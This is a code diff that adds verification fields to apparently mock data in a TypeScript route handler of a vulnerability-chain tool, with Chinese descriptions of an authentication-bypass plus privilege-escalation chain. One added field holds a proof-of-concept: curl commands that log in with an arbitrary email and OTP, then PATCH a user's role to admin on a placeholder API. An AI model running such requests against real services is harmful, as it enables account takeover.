@@ -1334,6 +1334,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       finding_count: 2,
       single_count: 2,
       combo_count: 1,
+      verified_count: 1,
       chains: [
         {
           kind: "combo",
@@ -1343,7 +1344,18 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           projected_impact: "critical",
           confidence: "high",
           knowledge_hint: "认证绕过 越权 垂直提权 管理员",
+          chain_key: "mockcombo0001ab",
           summary: "认证缺陷取得任意低权会话，叠加越权写入把普通账户提权为管理员。",
+          verification: {
+            chain_key: "mockcombo0001ab",
+            title: "认证缺陷 + 越权 → 管理员接管",
+            status: "usable",
+            impact: "critical",
+            evidence:
+              '第1步：用认证缺陷以任意邮箱登录拿到普通会话（200 + Set-Cookie session=…）。第2步：带该会话 PATCH /api/users/1002 {"role":"admin"} 返回 200，再次读取该用户 role=admin，整条链走通，可接管管理员。',
+            poc: "# 1) 认证缺陷拿低权会话\ncurl -i -s https://api.acme.com/login \\\n  -d 'email=attacker@test.com&otp=000000'\n# → 200, Set-Cookie: session=eyJ...\n\n# 2) 越权写把自己提成 admin\ncurl -i -s -X PATCH https://api.acme.com/api/users/1002 \\\n  -H 'Cookie: session=eyJ...' \\\n  -H 'Content-Type: application/json' \\\n  --data '{\"role\":\"admin\"}'\n# → 200 OK，role 已变更为 admin，验证可用",
+            updated_at: new Date().toISOString(),
+          },
           steps: [
             {
               order: 1,
@@ -1374,6 +1386,16 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           projected_impact: "high",
           confidence: "medium",
           knowledge_hint: "IDOR 越权 水平垂直 账户接管",
+          chain_key: "mocksingle002cd",
+          verification: {
+            chain_key: "mocksingle002cd",
+            title: "越权访问 → 批量数据 → 账户接管",
+            status: "pending",
+            impact: "",
+            evidence: "",
+            poc: "",
+            updated_at: new Date().toISOString(),
+          },
           summary: "基于该漏洞类别的标准升级路径，逐级评估可达的最终影响。",
           steps: [
             {
